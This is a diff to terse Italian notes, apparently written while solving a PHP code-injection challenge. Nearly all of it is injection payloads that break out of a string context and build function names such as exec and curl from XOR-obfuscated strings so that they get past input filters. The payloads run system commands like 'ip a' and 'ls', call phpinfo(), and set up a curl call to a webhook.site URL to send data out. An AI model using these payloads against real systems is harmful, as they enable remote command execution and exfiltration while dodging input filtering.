@@ -26,6 +26,23 @@ Altre sol:
 
 - "} die(${"dlag" | "blag"});//"
 
-- "} {("AYBZXSX" ^ "1123567")();" # Qui c'è scritto Php info (da rivedere)
+- };print(("AYBZXSX" ^ "1123657")());// # Stampa e richiama phpinfo()
 
 - "}; ${$variables{0}}{0}(${$strings{4}}); ?>"
+
+--- 
+
+- system
+Provo hack serio
+
+};print(("1BK@BPZ" ^ "1123657")("ip a"));//
+
+https://webhook.site/d3c2dc68-0ba8-4415-be97-f2fa2f7c3835
+25512huu0582551t2355uTRSPTSWylqSQylWWPTlSUxvlVPVQPVvSRyRT
+ZAAAARZZGPZZZZZZAZAPZ0a0b00aAAA10AAccaaA10AAA0b00b0A0aAaa
+
+};print(("ZAAZ" ^ "9436")("25512huu0582551t2355uTRSPTSWylqSQylWWPTlSUxvlVPVQPVvSRyRT" ^ "ZAAAARZZGPZZZZZZAZAPZ0a0b00aAAA10AAccaaA10AAA0b00b0A0aAaa"));//
+
+- exec
+
+};print(("TIWP" ^ "1123")("Z1" ^ "6B"));//
